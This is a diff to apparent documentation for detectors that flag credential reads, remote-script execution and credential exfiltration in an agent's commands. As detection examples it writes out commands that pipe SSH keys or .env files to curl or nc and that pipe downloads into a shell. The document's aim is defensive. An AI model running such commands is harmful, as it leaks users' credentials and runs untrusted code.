@@ -103,9 +103,9 @@ numbers refer to the GitHub repository.
     (`detectors/security/shell_words.py`, no regex): the program after wrappers (`sudo`,
     `xargs`, ...) must read files (`cat`, `less`, `head`, `grep`, `type`, `Get-Content`,
     `cp`/`scp` sources, a `<` redirect, `$(cat ...)`, ...; a `>`/`>>` target is not a read),
-    and the path must match
-    `is_sensitive_path` or the exact credential names of the docs-lookup check (`.env*` except
-    `.env.example` / `.sample` / `.template`). Quoted prose (commit messages, `python -c`
+    and the path must match `is_sensitive_path`, the file tools' rule, so templates
+    (`.env.example`, `.env.local.example`, `config/.env.dist`, `.env.defaults`) count for a
+    command exactly as for Read. `${HOME}`-style names keep their path. Quoted prose (commit messages, `python -c`
     programs) and data heredoc bodies (`cat > f <<'EOF'`) are not read as commands; text a shell
     runs (`bash -c '...'`, `ssh host '...'`, a heredoc fed to `bash`) is. A quoted one-line
     path with spaces stays one path (`type "C:\Users\Jane Doe\.aws\credentials"`). Loading a
@@ -117,16 +117,21 @@ numbers refer to the GitHub repository.
     ...)`, `sh -c "$(curl ...)"`, `iex (iwr ...)`, `irm ... | iex`) is now `remote_script`
     (high, risk class: at risk alone, never compromised). The verdict is the command guard's
     own pipe-to-shell answer (`guard.check_command`) and config-scan's PowerShell forms.
-  - `credential_exfil` (critical, compromise class) now also links a credential read (file tool
-    or command) to a later network action or upload command in its 10-action window (`curl
+  - `credential_exfil` (critical, compromise class) now also fires on a shell upload (`curl
     -d/--data*/-F/--form*/-T/--json`, `wget --post-*`, `Invoke-RestMethod -Body/-InFile`, `nc`
-    reading a pipe or file), and fires on one command whose upload sends a credential file
-    itself (`curl -d @.env URL`, `-F f=@key`, `-T key`, `wget --post-file`,
-    `Invoke-RestMethod -InFile`, `curl -d "$(cat .env)"`) or reads it from a pipe or `<` file
-    (`cat ~/.ssh/id_rsa | curl -d @- URL`, `| nc host port`). A file only named elsewhere in
-    the command (`source .env && curl -d '{}' URL`) does not count. An upload whose every host
+    reading a pipe or file) that sends a credential file: one that carries it itself (`curl -d
+    @.env URL`, `-F f=@key`, `-T key`, `wget --post-file`, `Invoke-RestMethod -InFile`, `curl
+    -d "$(cat .env)"`, `"@${HOME}/.ssh/id_rsa"`), reads it from a pipe or `<` file (`cat
+    ~/.ssh/id_rsa | curl -d @- URL`, `| nc host port`), or, within the 10-action window,
+    carries a file read as a credential earlier (file tool or command, same path in any
+    spelling) or a file a command copied one into (`cat ~/.aws/credentials > /tmp/c`, then
+    `curl --data-binary @/tmp/c`). An upload of other files or inline data after a read is not
+    linked (`cat .env`, then `curl -F f=@build.zip`), and a shell read is not linked to a later
+    WebFetch. A file only named elsewhere in the command (`source .env && curl -d '{}' URL`)
+    does not count. An upload whose every host
     is loopback (`localhost`, 127.0.0.0/8, `[::1]`, `0.0.0.0`; bracket rules of #264) is not
-    linked: the data stays on the machine. WebFetch links as before. A method alone (`curl -X
+    linked: the data stays on the machine. A file tool's read followed by WebFetch links as
+    before. A method alone (`curl -X
     POST URL`), a curl TLS key (`--cert`, `--key`) and a literal value (`--data-raw @x`,
     `--form-string f=@x`) are not file uploads. A plain `curl` to a paste host alone is
     unchanged (no new host rule).
